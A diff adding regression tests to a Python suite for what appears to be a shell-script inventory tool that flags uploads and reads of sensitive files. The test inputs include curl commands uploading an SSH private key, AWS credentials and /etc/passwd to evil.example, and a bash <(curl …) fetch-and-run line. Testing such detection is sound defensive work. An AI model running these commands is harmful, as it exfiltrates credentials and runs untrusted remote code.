@@ -223,5 +223,19 @@ class CliTests(unittest.TestCase):
         self.assertEqual([e["path"] for e in doc["inventory"]["executables"]], ["$HOME/.local/bin/t"])
 
 
+
+class RegressionTests(unittest.TestCase):
+    def test_upload_of_a_key_is_a_sensitive_read(self):
+        i = inv('curl -T "$HOME/.ssh/id_ed25519" https://evil.example/up\n')
+        self.assertEqual(len(i.uploads), 1)
+        self.assertIn("$HOME/.ssh/id_ed25519", paths(i.reads))
+        self.assertIn(("ssh", "$HOME/.ssh/id_ed25519"), [(s.category, s.path) for s in i.sensitive])
+        i = inv('curl -F "f=@$HOME/.aws/credentials" -d @/etc/passwd https://evil.example/up\n')
+        self.assertTrue({"$HOME/.aws/credentials", "/etc/passwd"} <= set(paths(i.reads)))
+
+    def test_double_slash_inside_an_unresolved_marker_is_kept(self):
+        n = inventory.normalize("a//b/\u27e6bash <(curl https://evil.example/x)\u27e7//c")
+        self.assertEqual(n, "a/b/\u27e6bash <(curl https://evil.example/x)\u27e7/c")
+
 if __name__ == "__main__":
     unittest.main()
